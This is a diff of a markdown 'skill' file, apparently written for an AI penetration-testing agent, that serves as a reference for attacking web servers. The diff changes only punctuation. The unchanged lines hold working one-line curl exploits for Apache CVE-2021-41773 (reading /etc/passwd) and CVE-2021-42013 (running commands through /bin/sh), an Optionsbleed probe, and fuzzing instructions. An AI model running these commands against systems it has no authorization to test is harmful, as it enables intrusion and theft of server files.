@@ -1,6 +1,6 @@
 ---
 name: svc-web-server
-description: Web SERVER software (not app-layer) attack techniques — server misconfigs, known server CVEs, path traversal, exposed status/config. Use when you fingerprint the web server itself (for app-layer bugs use the web-<class> skills). Triggers - Server header, Apache 2.4.49/2.4.50, nginx alias traversal, IIS, Tomcat, /server-status, .htaccess.
+description: Web SERVER software (not app-layer) attack techniques - server misconfigs, known server CVEs, path traversal, exposed status/config. Use when you fingerprint the web server itself (for app-layer bugs use the web-<class> skills). Triggers - Server header, Apache 2.4.49/2.4.50, nginx alias traversal, IIS, Tomcat, /server-status, .htaccess.
 ---
 
 # Web Server Attack Reference
@@ -10,7 +10,7 @@ description: Web SERVER software (not app-layer) attack techniques — server mi
 - **CVE-2021-41773** (Apache 2.4.49): Path traversal via `curl 'http://<t>/cgi-bin/.%2e/%2e%2e/etc/passwd'`
 - **CVE-2021-42013** (Apache 2.4.49-50): RCE via `curl 'http://<t>/cgi-bin/.%%32%65/.%%32%65/bin/sh' -d 'echo;id'`
 - **CVE-2019-0211** (Apache 2.4.17-2.4.38): Local privesc via scoreboard manipulation
-- **CVE-2017-9798** (Optionsbleed): `curl -sI -X OPTIONS http://<t>/` — leaks memory
+- **CVE-2017-9798** (Optionsbleed): `curl -sI -X OPTIONS http://<t>/` - leaks memory
 
 ### Misconfigurations
 ```bash
@@ -87,12 +87,12 @@ ffuf -w paths.txt -u http://<t>/FUZZ -mc 200,301,302,401,403 -maxtime 100 -o ffu
 # then (separate command): gobuster_parse on the results
 ```
 
-A `for ext in bak old ...; do curl ...; done` loop is the WRONG pattern — use the ffuf
+A `for ext in bak old ...; do curl ...; done` loop is the WRONG pattern - use the ffuf
 run above. If ffuf/gobuster is missing, install it (`apt install -y ffuf gobuster`)
 rather than looping curl.
 
 ## Authenticated testing
-Needing a session cookie/header is NOT a reason to hand-run curl — every tool carries auth:
+Needing a session cookie/header is NOT a reason to hand-run curl - every tool carries auth:
 - ffuf `-H "Cookie: ..."` / `-b`, gobuster `--cookies`, nuclei `-H`, sqlmap `--cookie=`, feroxbuster `-H`.
 - A single `curl -b` is only for a one-off PoC, never "curl for all requests".
 
@@ -108,7 +108,7 @@ Needing a session cookie/header is NOT a reason to hand-run curl — every tool 
 - Drop `-s` (see progress). If throttled, LOWER `-t` and add `-p 0.1`.
 
 ## Output Rules
-- Never curl-loop over paths — that's what ffuf/gobuster are for. Single `curl` only for one-off requests.
+- Never curl-loop over paths - that's what ffuf/gobuster are for. Single `curl` only for one-off requests.
 - For gobuster/ffuf: use `-q -n --no-error` or `-mc` match codes to suppress noise, then `gobuster_parse`.
 - Redirect large output to files. Never paste >50 lines of raw tool output.
 - Use `gobuster_parse` and `nuclei_parse` for auto-processing.
